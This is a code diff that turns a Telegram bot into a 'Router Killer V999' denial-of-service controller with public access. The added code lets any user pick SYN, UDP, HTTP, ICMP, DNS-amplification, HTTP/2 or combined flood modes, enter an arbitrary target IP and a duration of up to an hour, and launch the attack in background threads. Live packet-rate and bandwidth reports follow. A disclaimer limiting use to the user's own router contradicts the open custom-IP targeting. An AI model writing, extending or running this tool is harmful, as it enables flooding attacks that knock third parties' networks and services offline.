-        keyboard.append([InlineKeyboardButton("❌ Cancel", callback_data="cancel")])
-        await query.edit_message_text(
-            "❌ Select rule:",
-            reply_markup=InlineKeyboardMarkup(keyboard)
+        return
+
+    # ═══════════ HELP ═══════════
+    if data == "help":
+        bot.edit_message_text(
+            "☠️ **HELP - ROUTER KILLER V999**\n\n"
+            "**🎯 How to Launch Attack:**\n"
+            "1️⃣ Select attack mode\n"
+            "2️⃣ Select target IP\n"
+            "3️⃣ Choose duration\n"
+            "4️⃣ Confirm & Launch\n\n"
+            "**📊 Commands:**\n"
+            "/status - Live status\n"
+            "/stop - Stop attack\n"
+            "/stats - Bot statistics\n\n"
+            "⚠️ **Only for YOUR OWN router!**",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=back_keyboard("main_menu"),
+            parse_mode='Markdown'
         )
-    
-    elif query.data.startswith("remove_"):
-        idx = int(query.data.split("_")[1])
-        if remove_custom_rule(user_id, idx):
-            await query.edit_message_text(f"✅ Rule #{idx+1} removed")
+        return
+
+    # ═══════════ STATS ═══════════
+    if data == "stats":
+        uptime = time.time() - bot_stats['started_at']
+        hours = int(uptime // 3600)
+        minutes = int((uptime % 3600) // 60)
+
+        bot.edit_message_text(
+            f"╔══════════════════════════════╗\n"
+            f"║   📊 **BOT STATISTICS**          ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"👥 Users: {len(bot_stats['total_users'])}\n"
+            f"🎯 Attacks: {bot_stats['total_attacks']:,}\n"
+            f"⏱️ Uptime: {hours}h {minutes}m\n"
+            f"🌍 Status: 🟢 ONLINE",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=back_keyboard("main_menu"),
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ MODE SELECTION ═══════════
+    if data.startswith("mode_"):
+        mode = data.replace("mode_", "")
+        user['mode'] = mode
+
+        mode_names = {
+            "syn": "💀 SYN FLOOD",
+            "udp": "🌊 UDP TSUNAMI",
+            "http": "🏔️ HTTP AVALANCHE",
+            "icmp": "📡 ICMP FLOOD",
+            "dns": "🌐 DNS AMPLIFY",
+            "http2": "💥 HTTP/2 ATTACK",
+            "all": "☠️ FULL APOCALYPSE"
+        }
+
+        bot.edit_message_text(
+            f"✅ **Mode Selected:** {mode_names.get(mode, mode)}\n\n"
+            f"╔══════════════════════════════╗\n"
+            f"║   🎯 **STEP 1: SELECT TARGET** ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"Choose a common router IP or enter custom:",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=target_keyboard(mode),
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ TARGET SELECTION ═══════════
+    if data.startswith("target_"):
+        parts = data.split("_", 2)
+        mode = parts[1]
+        target = parts[2]
+        user['target'] = target
+
+        bot.edit_message_text(
+            f"✅ **Mode:** {mode.upper()}\n"
+            f"✅ **Target:** `{target}`\n\n"
+            f"╔══════════════════════════════╗\n"
+            f"║  ⏱️ **STEP 2: SELECT TIME**    ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"Choose attack duration:",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=duration_keyboard(mode, target),
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ CUSTOM IP ═══════════
+    if data.startswith("custom_ip_"):
+        mode = data.replace("custom_ip_", "")
+        user['waiting_for'] = f'ip_{mode}'
+        user['mode'] = mode
+
+        bot.edit_message_text(
+            f"╔══════════════════════════════╗\n"
+            f"║  ✏️ **ENTER CUSTOM IP**         ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"📝 Send me the target IP address:\n\n"
+            f"Example: `192.168.1.1`",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ DURATION SELECTION ═══════════
+    if data.startswith("dur_"):
+        parts = data.split("_", 3)
+        mode = parts[1]
+        target = parts[2]
+        duration = int(parts[3])
+
+        user['duration'] = duration
+        user['target'] = target
+        user['mode'] = mode
+
+        bot.edit_message_text(
+            f"╔══════════════════════════════╗\n"
+            f"║  ✅ **READY TO LAUNCH**         ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"🎯 **Target:** `{target}`\n"
+            f"💀 **Mode:** {mode.upper()}\n"
+            f"⏱️ **Duration:** {duration}s\n\n"
+            f"⚠️ **Confirm attack?**",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=confirm_keyboard(mode, target, duration),
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ CUSTOM DURATION ═══════════
+    if data.startswith("custom_dur_"):
+        parts = data.split("_", 3)
+        mode = parts[2]
+        target = parts[3]
+        user['waiting_for'] = f'dur_{mode}_{target}'
+        user['mode'] = mode
+        user['target'] = target
+
+        bot.edit_message_text(
+            f"╔══════════════════════════════╗\n"
+            f"║  ⏱️ **CUSTOM DURATION**        ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"📝 Send me the duration in seconds:\n\n"
+            f"Example: `90` (90 seconds)\n\n"
+            f"Range: 5-3600 seconds",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ START ATTACK ═══════════
+    if data.startswith("start_"):
+        parts = data.split("_", 3)
+        mode = parts[1]
+        target = parts[2]
+        duration = int(parts[3])
+
+        user['mode'] = mode
+        user['target'] = target
+        user['duration'] = duration
+
+        launch_attack(uid, call.message.message_id)
+        return
+
+    # ═══════════ STOP ATTACK ═══════════
+    if data == "stop":
+        if not user['running']:
+            bot.edit_message_text(
+                "⚠️ **No attack running!**",
+                chat_id=uid,
+                message_id=call.message.message_id,
+                reply_markup=back_keyboard("main_menu"),
+                parse_mode='Markdown'
+            )
+            return
+
+        user['running'] = False
+        if user['engine']:
+            user['engine'].running = False
+
+        elapsed = time.time() - user['start_time'] if user['start_time'] else 0
+        rate = user['attack_count'] / max(elapsed, 1)
+
+        bot.edit_message_text(
+            f"╔══════════════════════════════╗\n"
+            f"║  ⏹️ **ATTACK STOPPED!**        ║\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"📦 **Total Attacks:** {user['attack_count']:,}\n"
+            f"⏱️ **Duration:** {elapsed:.1f}s\n"
+            f"⚡ **Average Rate:** {rate:,.0f}/s\n\n"
+            f"🎯 Target: `{user['target']}`\n"
+            f"💀 Mode: {user['mode'].upper()}",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=back_keyboard("main_menu"),
+            parse_mode='Markdown'
+        )
+        return
+
+    # ═══════════ LIVE STATUS ═══════════
+    if data in ["live_status", "refresh_status"]:
+        if not user['running']:
+            bot.answer_callback_query(call.id, "⚠️ No attack running!", show_alert=True)
+            return
+        send_live_status(uid, call.message.message_id)
+        return
+
+
+# ══════════════════════════════════════════════════════════════════════════
+# 📊 Live Status Sender
+# ══════════════════════════════════════════════════════════════════════════
+
+def send_live_status(uid, message_id=None):
+    """Send live attack status"""
+    user = get_user(uid)
+    if not user['running']:
+        return
+
+    engine = user['engine']
+    if not engine:
+        return
+
+    elapsed = time.time() - user['start_time']
+    remaining = max(0, user['duration'] - elapsed)
+    rate = engine.attack_count / max(elapsed, 1)
+    progress = min(100, (elapsed / user['duration']) * 100)
+
+    # Progress bar
+    bar_length = 20
+    filled = int(bar_length * progress / 100)
+    bar = '█' * filled + '░' * (bar_length - filled)
+
+    mb_sent = engine.bytes_sent / 1024 / 1024
+    mbps = (engine.bytes_sent / 1024 / 1024) / max(elapsed, 1)
+
+    # Emoji indicator
+    if rate > 5000:
+        speed_emoji = "🔥🔥🔥"
+    elif rate > 1000:
+        speed_emoji = "🔥🔥"
+    elif rate > 100:
+        speed_emoji = "🔥"
+    else:
+        speed_emoji = "⚡"
+
+    text = f"""
+╔══════════════════════════════╗
+║   ☠️ **ATTACK IN PROGRESS** ☠️  ║
+╚══════════════════════════════╝
+
+🎯 **Target:** `{user['target']}`
+💀 **Mode:** {user['mode'].upper()}
+
+**📊 Progress:**
+`[{bar}] {progress:.0f}%`
+
+**📈 Live Statistics:**
+┌────────────────────────┐
+│ 📦 Attacks:  {engine.attack_count:,}
+│ ⚡ Rate:     {rate:,.0f}/s {speed_emoji}
+│ 💾 Data:     {mb_sent:.2f} MB
+│ 🌐 Bandwidth: {mbps:.2f} MB/s
+│ ⏱️ Elapsed:  {elapsed:.0f}s
+│ ⏳ Remaining: {remaining:.0f}s
+└────────────────────────┘
+
+🟢 **STATUS:** ATTACKING...
+"""
+
+    try:
+        if message_id:
+            bot.edit_message_text(
+                text,
+                chat_id=uid,
+                message_id=message_id,
+                reply_markup=attack_control_keyboard(),
+                parse_mode='Markdown'
+            )
         else:
-            await query.edit_message_text("❌ Failed")
-    
-    elif query.data.startswith("mode_"):
-        mode = query.data.split("_")[1]
-        set_user_mode(user_id, mode)
-        await query.edit_message_text(f"✅ Mode: {mode.upper()}")
-    
-    elif query.data == "reset_rules":
-        set_user_mode(user_id, "default")
-        await query.edit_message_text("🔄 Reset to default")
-    
-    elif query.data == "cancel":
-        await query.edit_message_text("❌ Cancelled")
+            bot.send_message(
+                uid,
+                text,
+                reply_markup=attack_control_keyboard(),
+                parse_mode='Markdown'
+            )
+    except:
+        pass
 
-async def error_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    print(f"⚠️ Error: {context.error}")
 
-# ------------------ MAIN ------------------
-def main():
-    if not BOT_TOKEN:
-        print("❌ BOT_TOKEN missing")
+# ══════════════════════════════════════════════════════════════════════════
+# 🔥 Launch Attack
+# ══════════════════════════════════════════════════════════════════════════
+
+def launch_attack(uid, message_id):
+    """Launch attack with live updates"""
+    user = get_user(uid)
+
+    if user['running']:
+        try:
+            bot.edit_message_text(
+                "⚠️ **Attack already running!**\n\nUse /stop to stop.",
+                chat_id=uid,
+                message_id=message_id,
+                reply_markup=attack_control_keyboard(),
+                parse_mode='Markdown'
+            )
+        except:
+            pass
         return
 
-    print(f"🤖 Starting {BOT_NAME}...")
-    app = Application.builder().token(BOT_TOKEN).build()
+    user['running'] = True
+    user['attack_count'] = 0
+    user['start_time'] = time.time()
 
-    app.add_handler(CommandHandler("start", start_command))
-    app.add_handler(CommandHandler("help", help_command))
-    app.add_handler(CommandHandler("rules", rules_command))
-    app.add_handler(CommandHandler("setmode", setmode_command))
-    app.add_handler(CommandHandler("addrule", addrule_command))
-    app.add_handler(CommandHandler("removerule", removerule_command))
-    app.add_handler(CommandHandler("ask", ask_command))
-    app.add_handler(CallbackQueryHandler(button_callback))
+    engine = AttackEngine()
+    engine.running = True
+    engine.start_time = time.time()
+    user['engine'] = engine
 
-    app.add_handler(
-        MessageHandler(
-            filters.TEXT & ~filters.COMMAND,
-            handle_message
+    target = user['target']
+    duration = user['duration']
+    mode = user['mode']
+
+    bot_stats['total_attacks'] += 1
+
+    # Initial launch message
+    mode_names = {
+        "syn": "💀 SYN FLOOD",
+        "udp": "🌊 UDP TSUNAMI",
+        "http": "🏔️ HTTP AVALANCHE",
+        "icmp": "📡 ICMP FLOOD",
+        "dns": "🌐 DNS AMPLIFY",
+        "http2": "💥 HTTP/2 ATTACK",
+        "all": "☠️ FULL APOCALYPSE"
+    }
+
+    try:
+        bot.edit_message_text(
+            f"""
+╔══════════════════════════════╗
+║   🚀 **ATTACK LAUNCHED!**       ║
+╚══════════════════════════════╝
+
+🎯 **Target:** `{target}`
+💀 **Mode:** {mode_names.get(mode, mode)}
+⏱️ **Duration:** {duration}s
+
+⚡ **Initializing...**
+🔄 Please wait for live updates...
+""",
+            chat_id=uid,
+            message_id=message_id,
+            reply_markup=attack_control_keyboard(),
+            parse_mode='Markdown'
         )
+    except:
+        pass
+
+    # ═══════════ BACKGROUND ATTACK THREAD ═══════════
+    def runner():
+        try:
+            if mode == "syn":
+                engine.syn_flood(target, 80, duration)
+            elif mode == "udp":
+                engine.udp_flood(target, 53, duration)
+            elif mode == "http":
+                engine.http_flood(target, 80, duration)
+            elif mode == "icmp":
+                engine.icmp_flood(target, duration)
+            elif mode == "dns":
+                engine.dns_amplify(target, duration)
+            elif mode == "http2":
+                engine.http2_attack(target, 443, duration)
+            else:
+                engine.full_apocalypse(target, duration)
+        except Exception as e:
+            pass
+        finally:
+            user['attack_count'] = engine.attack_count
+
+    # ═══════════ LIVE UPDATE THREAD ═══════════
+    def live_updater():
+        """Updates live status every 3 seconds"""
+        update_count = 0
+        while user['running'] and time.time() - user['start_time'] < duration:
+            time.sleep(3)
+            if not user['running']:
+                break
+
+            user['attack_count'] = engine.attack_count
+            update_count += 1
+
+            # Send live update every 3 seconds
+            if update_count % 1 == 0:
+                try:
+                    send_live_status(uid, message_id)
+                except:
+                    pass
+
+        # Final message
+        if user['running']:
+            user['running'] = False
+            engine.running = False
+
+            elapsed = time.time() - user['start_time']
+            final_count = engine.attack_count
+            rate = final_count / max(elapsed, 1)
+            mb_sent = engine.bytes_sent / 1024 / 1024
+
+            try:
+                bot.edit_message_text(
+                    f"""
+╔══════════════════════════════╗
+║  ✅ **ATTACK COMPLETE!**        ║
+╚══════════════════════════════╝
+
+🎯 **Target:** `{target}`
+💀 **Mode:** {mode_names.get(mode, mode)}
+
+**📊 Final Statistics:**
+┌────────────────────────┐
+│ 📦 Total Attacks: {final_count:,}
+│ ⚡ Avg Rate:      {rate:,.0f}/s
+│ 💾 Data Sent:     {mb_sent:.2f} MB
+│ ⏱️ Duration:      {elapsed:.0f}s
+└────────────────────────┘
+
+🔍 **Check your router:**
+`http://{target}`
+
+🟢 Status: COMPLETED
+""",
+                    chat_id=uid,
+                    message_id=message_id,
+                    reply_markup=back_keyboard("main_menu"),
+                    parse_mode='Markdown'
+                )
+            except:
+                pass
+
+    # Start both threads
+    attack_thread = threading.Thread(target=runner, daemon=True)
+    attack_thread.start()
+
+    live_thread = threading.Thread(target=live_updater, daemon=True)
+    live_thread.start()
+
+    user['attack_thread'] = attack_thread
+
+
+# ══════════════════════════════════════════════════════════════════════════
+# 📨 Text Handler
+# ══════════════════════════════════════════════════════════════════════════
+
+@bot.message_handler(func=lambda m: True)
+def text_handler(message):
+    uid = message.from_user.id
+    user = get_user(uid)
+    text = message.text.strip()
+    bot_stats['total_users'].add(uid)
+
+    # ═══ CUSTOM IP INPUT ═══
+    if user['waiting_for'] and user['waiting_for'].startswith('ip_'):
+        mode = user['waiting_for'].replace('ip_', '')
+
+        # Validate IP
+        try:
+            socket.inet_aton(text)
+            user['target'] = text
+            user['mode'] = mode
+            user['waiting_for'] = None
+
+            bot.send_message(
+                uid,
+                f"✅ **Target IP Set!**\n\n"
+                f"🎯 IP: `{text}`\n"
+                f"💀 Mode: {mode.upper()}\n\n"
+                f"╔══════════════════════════════╗\n"
+                f"║  ⏱️ **SELECT DURATION**        ║\n"
+                f"╚══════════════════════════════╝\n\n"
+                f"Choose attack duration:",
+                reply_markup=duration_keyboard(mode, text),
+                parse_mode='Markdown'
+            )
+        except:
+            bot.send_message(
+                uid,
+                f"❌ **Invalid IP Address!**\n\n"
+                f"Please send a valid IP like:\n"
+                f"`192.168.1.1`",
+                parse_mode='Markdown'
+            )
+        return
+
+    # ═══ CUSTOM DURATION INPUT ═══
+    if user['waiting_for'] and user['waiting_for'].startswith('dur_'):
+        try:
+            duration = int(text)
+            if duration < 5 or duration > 3600:
+                bot.send_message(
+                    uid,
+                    "❌ **Duration must be 5-3600 seconds!**",
+                    parse_mode='Markdown'
+                )
+                return
+
+            parts = user['waiting_for'].replace('dur_', '').split('_', 1)
+            mode = parts[0]
+            target = parts[1] if len(parts) > 1 else user['target']
+
+            user['duration'] = duration
+            user['target'] = target
+            user['mode'] = mode
+            user['waiting_for'] = None
+
+            bot.send_message(
+                uid,
+                f"╔══════════════════════════════╗\n"
+                f"║  ✅ **READY TO LAUNCH**         ║\n"
+                f"╚══════════════════════════════╝\n\n"
+                f"🎯 **Target:** `{target}`\n"
+                f"💀 **Mode:** {mode.upper()}\n"
+                f"⏱️ **Duration:** {duration}s\n\n"
+                f"⚠️ **Confirm attack?**",
+                reply_markup=confirm_keyboard(mode, target, duration),
+                parse_mode='Markdown'
+            )
+        except:
+            bot.send_message(
+                uid,
+                "❌ **Invalid number!**\n\nSend duration in seconds:",
+                parse_mode='Markdown'
+            )
+        return
+
+    # ═══ COMMANDS ═══
+    if text.startswith('/'):
+        return
+
+    # ═══ DEFAULT ═══
+    bot.send_message(
+        uid,
+        "❓ **Unknown command**\n\nUse /start for main menu!",
+        reply_markup=main_menu(),
+        parse_mode='Markdown'
     )
 
-    app.add_error_handler(error_handler)
 
-    print("✅ Bot is running...")
-    app.run_polling(allowed_updates=Update.ALL_TYPES)
+# ══════════════════════════════════════════════════════════════════════════
+# 🚀 Main
+# ══════════════════════════════════════════════════════════════════════════
 
 if __name__ == "__main__":
-    main()
+    print("""
+    ╔══════════════════════════════════════════════════════════╗
+    ║  ☠️😈💀 TELEGRAM ROUTER KILLER V999 💀😈☠️              ║
+    ║                                                          ║
+    ║  [ＭＤ] [ＪＡＨＩＤ] [ＨＡＳＡＮ] [ＲＡＢＢＩ]              ║
+    ║  💀 𝓒𝔂𝓫𝓮𝓻 𝓜𝓪𝓯𝓲𝓪 | 𝓒.𝓣.𝓜 | ︻デ═一 ████ 𝟏𝟎𝟎%      ║
+    ║                                                          ║
+    ║  🌍 Public Access Mode                                  ║
+    ║  📊 Live Progress Tracking                              ║
+    ║  🎨 Modern UI                                           ║
+    ║                                                          ║
+    ║  ✅ Bot is running...                                   ║
+    ║  📱 Send /start in Telegram                             ║
+    ╚══════════════════════════════════════════════════════════╝
+    """)
+
+    try:
+        bot.infinity_polling(timeout=30, long_polling_timeout=30)
+    except KeyboardInterrupt:
+        print("\n⏹ Bot stopped")
+    except Exception as e:
+        print(f"❌ Error: {e}")
